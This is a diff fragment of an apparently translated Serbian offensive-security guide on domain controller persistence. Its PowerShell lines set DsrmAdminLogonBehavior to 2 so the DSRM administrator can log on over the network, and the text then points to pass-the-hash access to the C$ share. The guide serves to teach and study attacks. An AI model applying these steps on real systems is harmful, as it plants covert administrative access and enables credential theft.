@@ -16,9 +16,9 @@ $lsaPath = 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa'
 $current = Get-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -ErrorAction SilentlyContinue
 
 if ($null -eq $current) {
-New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
+    New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
 } else {
-Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
+    Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
 }
 ```
 Oporavljena hash vrednost se zatim može koristiti u pass-the-hash sesiji za pristup resursima kao što je administrativni `C$` share. Za ovaj lokalni nalog koristite ime računara kontrolera domena kao vrednost za `/domain`:<sup>[[3]](#references)</sup>
